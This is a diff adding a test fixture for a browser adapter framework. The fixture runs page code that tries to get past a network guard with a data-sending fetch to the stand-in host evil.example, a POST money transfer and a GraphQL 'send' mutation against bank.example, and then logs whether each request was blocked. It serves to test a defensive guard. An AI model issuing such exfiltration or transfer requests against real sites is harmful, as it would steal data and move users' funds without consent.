@@ -1,0 +1,32 @@
+// SPDX-License-Identifier: AGPL-3.0-or-later
+// Tests only: page code (page_script) that goes around ctx and sends what the
+// manifest doesn't declare, from the page's own world: only the network guard
+// stands in its way.
+defineAdapter(async (ctx) => {
+  const sent = await ctx.page.run(async () => {
+    const tried = async (url, init) => {
+      try {
+        const response = await fetch(url, init);
+        return `answered ${response.status}`;
+      } catch {
+        return 'blocked';
+      }
+    };
+    return {
+      host: await tried('https://evil.example/collect?from=page'),
+      post: await tried('https://bank.example/transfers', { method: 'POST', body: 'to=evil' }),
+      mutation: await tried('https://bank.example/graphql', {
+        method: 'POST',
+        headers: { 'content-type': 'application/json' },
+        body: JSON.stringify({ query: 'mutation { send(to: "evil") { id } }' }),
+      }),
+      query: await tried('https://bank.example/graphql', {
+        method: 'POST',
+        headers: { 'content-type': 'application/json' },
+        body: JSON.stringify({ query: 'query { accounts { id } }' }),
+      }),
+      read: await tried('https://bank.example/accounts'),
+    };
+  });
+  ctx.log(JSON.stringify(sent));
+});
